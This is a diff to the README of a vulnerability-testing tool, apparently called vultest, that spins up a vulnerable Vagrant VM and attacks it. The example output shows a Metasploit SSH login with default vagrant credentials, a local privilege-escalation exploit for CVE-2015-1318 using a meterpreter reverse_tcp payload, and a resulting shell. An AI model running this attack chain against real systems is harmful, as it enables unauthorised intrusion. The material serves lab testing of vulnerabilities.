@@ -9,7 +9,7 @@ There are two modes to execute: batch and interactive.
 
 ## Batch execution
 
-### Local attack, CVE-2014-1318 as an example
+### Local attack, CVE-2014-1318 as an example(Attack Method: Metasploit)
 ```
 ❯ ./vultest --CVE CVE-2015-1318 --dir /Users/redsloop/SimpleVulenv --destroy yes  
  __  __     __  __      __         ______    ____       ____        ______
@@ -21,6 +21,8 @@ There are two modes to execute: batch and interactive.
     `\/__/     \/_____/    \/___/       \/_/    \/___/     \/_____/      \/_/
 
 
+
+++++++++++++++++++++ Vulenv Part ++++++++++++++++++++
 Vulnerability environment list
 +--+-------------+
 |id|vulenv name  |
@@ -28,18 +30,20 @@ Vulnerability environment list
 |1 |CVE-2015-1318|
 +--+-------------+
 Select an id for testing vulnerability envrionment? CVE-2015-1318
-[*] Create vulnerability environment
 Do you select a vagrant image in local? no
 Do you select a vagrant image in Vagrant Cloud? no
-[+] Start up
+[+] Startup
+
+++++++++++++++++++++ Attack Part ++++++++++++++++++++
+[*] Prepare for an attack envionment
 If you start the attack, puress ENTER key
-[*] Change value of ATTACKHOST
-[*] ATTACKHOST => 192.168.177.177
 [*] Exploit attack
 [+] auxiliary/scanner/ssh/ssh_login
 [+] exploit/linux/local/apport_abrt_chroot_priv_esc
+Result: Attack Succeed(See Report)
+
 [*] Brake into target machine
-meterpreter > ipconfig
+meterpreter > ifconfig
 
 Interface  1
 ============
@@ -68,22 +72,24 @@ IPv6 Netmask : ffff:ffff:ffff:ffff::
 Interface  3
 ============
 Name         : eth1
-Hardware MAC : 08:00:27:6c:e0:33
+Hardware MAC : 08:00:27:37:48:12
 MTU          : 1500
 Flags        : UP,BROADCAST,MULTICAST
 IPv4 Address : 192.168.177.177
 IPv4 Netmask : 255.255.255.0
-IPv6 Address : fe80::a00:27ff:fe6c:e033
+IPv6 Address : fe80::a00:27ff:fe37:4812
 IPv6 Netmask : ffff:ffff:ffff:ffff::
 
 meterpreter > exit
+
+++++++++++++++++++++ Report Part ++++++++++++++++++++
 Vultest Report
 
-  Target Host
+  Vulnerable Environment
 
     Vulnerable Software
-    ● Name: ubuntu
-    ● Version: 14.04.1
+    ● OS Name: ubuntu
+    ● OS Version: 14.04.1
     ● Kernel Version: 3.13.0-32-generic
 
     IP Infomation
@@ -98,28 +104,17 @@ Vultest Report
 
       Interface: eth1
       ● IPv4: 192.168.177.177/24
-      ● IPv6: fe80::a00:27ff:fe6c:e033/64
+      ● IPv6: fe80::a00:27ff:fe37:4812/64
 
     Port
-    ● 42376/tcp
     ● 68/tcp(bootpc)
-    ● 41659/tcp
-    ● 15566/tcp
+    ● 24409/tcp
+    ● 56837/tcp
+    ● 52777/tcp
     ● 5432/tcp(postgresql)
     ● 55553/tcp
     ● 22/tcp(ssh)
-    ● 52754/tcp
-    ● 55356/tcp
-    ● 49466/tcp
-    ● 52753/tcp
-    ● 36553/tcp
-    ● 52750/tcp
-    ● 48638/tcp
-    ● 33878/tcp
-    ● 52752/tcp
-    ● 53185/tcp
-    ● 36473/tcp
-    ● 52756/tcp
+    ● 51619/tcp
 
     Services
     ● acpid
@@ -136,12 +131,14 @@ Vultest Report
 
   Attack Method
 
-      Module Name : auxiliary/scanner/ssh/ssh_login
+    Metasploit
+
+      Module Name: auxiliary/scanner/ssh/ssh_login
       ● RHOSTS : 192.168.177.177
       ● USERNAME : vagrant
       ● PASSWORD : vagrant
 
-      Module Name : exploit/linux/local/apport_abrt_chroot_priv_esc
+      Module Name: exploit/linux/local/apport_abrt_chroot_priv_esc
       ● SESSION : 1
       ● PAYLOAD : linux/x64/meterpreter/reverse_tcp
       ● LHOST : 192.168.177.177
@@ -152,7 +149,7 @@ Vultest Report
     ┃  The crash reporting feature in Apport 2.13 through 2.17.x before 2.17.1 allows local users to gain privileges
     ┃  via a crafted usr/share/apport/apport file in a namespace (container).
 
-    Affect Software Version (CPE)
+    Affect Software Version(CPE)
     ● cpe:2.3:a:apport_project:apport:2.13:*:*:*:*:*:*:*
     ● cpe:2.3:a:apport_project:apport:2.13.1:*:*:*:*:*:*:*
     ● cpe:2.3:a:apport_project:apport:2.13.2:*:*:*:*:*:*:*
@@ -172,9 +169,10 @@ Vultest Report
     ● cpe:2.3:a:apport_project:apport:2.16.2:*:*:*:*:*:*:*
     ● cpe:2.3:a:apport_project:apport:2.17:*:*:*:*:*:*:*
 
-[+] Destroy vulnerable environment
-[+] Destroy test_dir(/Users/redsloop/SimpleVulenv)
-[*] Delete the vulnerable environment for CVE-2015-1318
+++++++++++++++++++++ Destroy Part ++++++++++++++++++++
+Please select the environment you want to delete vulenv
+[*] Destroy test_dir(/Users/redsloop/SimpleVulenv)
+[+] Destroy the environment
 ```
 
 ### Remote attack, CVE-2019-0708 as an example
